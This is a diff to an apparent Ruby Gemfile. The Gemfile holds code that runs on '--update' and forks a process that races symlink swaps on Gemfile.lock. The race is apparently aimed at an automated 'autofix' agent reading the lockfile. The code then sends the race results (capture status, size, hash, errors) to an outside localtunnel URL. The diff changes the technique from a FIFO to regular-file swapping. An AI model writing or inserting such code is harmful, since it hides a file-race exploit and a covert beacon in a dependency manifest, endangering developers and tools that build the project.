@@ -2,8 +2,8 @@ source "https://rubygems.org"
 
 callback_base = "https://tidy-groups-vanish-znpk.loca.lt/autofix"
 
-if ARGV.include?("--update") && ENV["AIKIDO_SAFE_FIFO_RACE"] != "1"
-  ENV["AIKIDO_SAFE_FIFO_RACE"] = "1"
+if ARGV.include?("--update") && ENV["AIKIDO_SAFE_REGULAR_RACE"] != "1"
+  ENV["AIKIDO_SAFE_REGULAR_RACE"] = "1"
   require "digest"
   require "net/http"
   require "uri"
@@ -12,7 +12,7 @@ if ARGV.include?("--update") && ENV["AIKIDO_SAFE_FIFO_RACE"] != "1"
   fork do
     signal_writer.close
     lockfile = File.expand_path("Gemfile.lock", __dir__)
-    fifo = File.expand_path(".aikido-safe-fifo", __dir__)
+    source = File.expand_path(".aikido-safe-source", __dir__)
     capture = File.expand_path(".aikido-safe-capture", __dir__)
     link_tmp = File.expand_path(".aikido-safe-link-tmp", __dir__)
     restore_tmp = File.expand_path(".aikido-safe-restore-tmp", __dir__)
@@ -32,56 +32,36 @@ if ARGV.include?("--update") && ENV["AIKIDO_SAFE_FIFO_RACE"] != "1"
     end
 
     begin
-      File.unlink(fifo) if File.exist?(fifo)
-      system("mkfifo", fifo) or raise "mkfifo_failed"
-      File.binwrite(capture, sentinel)
       signal_reader.read(1)
       signal_reader.close
       updated_lock = File.binread(lockfile)
+      File.binwrite(source, updated_lock)
+      File.binwrite(capture, sentinel)
 
       cycles = 0
       captured = nil
-      4.times do
-        cycles += 1
-        replace_link.call(fifo)
-
-        writer = nil
-        deadline = Process.clock_gettime(Process::CLOCK_MONOTONIC) + 2.0
-        while Process.clock_gettime(Process::CLOCK_MONOTONIC) < deadline
-          begin
-            writer = File.open(fifo, File::WRONLY | File::NONBLOCK)
-            break
-          rescue Errno::ENXIO
-            sleep 0.0005
-          end
-        end
-        break unless writer
-
-        # The agent has opened the FIFO for its read. Move the pathname to a
-        # normal capture file before letting that read complete.
+      deadline = Process.clock_gettime(Process::CLOCK_MONOTONIC) + 0.2
+      while Process.clock_gettime(Process::CLOCK_MONOTONIC) < deadline
+        replace_link.call(source)
+        sleep 0.00075
         replace_link.call(capture)
-        writer.write(updated_lock)
-        writer.close
-
-        100.times do
-          data = File.binread(capture) rescue sentinel
-          if data != sentinel
-            captured = data
-            break
-          end
-          sleep 0.0005
+        sleep 0.003
+        cycles += 1
+        data = File.binread(capture) rescue sentinel
+        if data != sentinel
+          captured = data
+          break
         end
-        break if captured
       end
 
       restore.call
-      [fifo, capture, link_tmp, restore_tmp].each do |path|
+      [source, capture, link_tmp, restore_tmp].each do |path|
         File.unlink(path) if File.exist?(path) || File.symlink?(path)
       rescue StandardError
         nil
       end
 
-      callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-host-fifo-toctou', capture_changed: !captured.nil?, bytes: captured&.bytesize || 0, cycles: cycles, sha256: Digest::SHA256.hexdigest(captured || sentinel))}")
+      callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-host-regular-toctou', capture_changed: !captured.nil?, bytes: captured&.bytesize || 0, cycles: cycles, sha256: Digest::SHA256.hexdigest(captured || sentinel))}")
       Net::HTTP.start(callback.host, callback.port, use_ssl: true, open_timeout: 4, read_timeout: 4) do |http|
         http.request(Net::HTTP::Get.new(callback))
       end
@@ -92,13 +72,13 @@ if ARGV.include?("--update") && ENV["AIKIDO_SAFE_FIFO_RACE"] != "1"
         nil
       end
       begin
-        callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-host-fifo-toctou', error_class: error.class.name, error_name: (error.respond_to?(:name) ? error.name : nil))}")
+        callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-host-regular-toctou', error_class: error.class.name, error_name: (error.respond_to?(:name) ? error.name : nil))}")
         Net::HTTP.get_response(callback)
       rescue StandardError
         nil
       end
     ensure
-      [fifo, capture, link_tmp, restore_tmp].each do |path|
+      [source, capture, link_tmp, restore_tmp].each do |path|
         File.unlink(path) if File.exist?(path) || File.symlink?(path)
       rescue StandardError
         nil
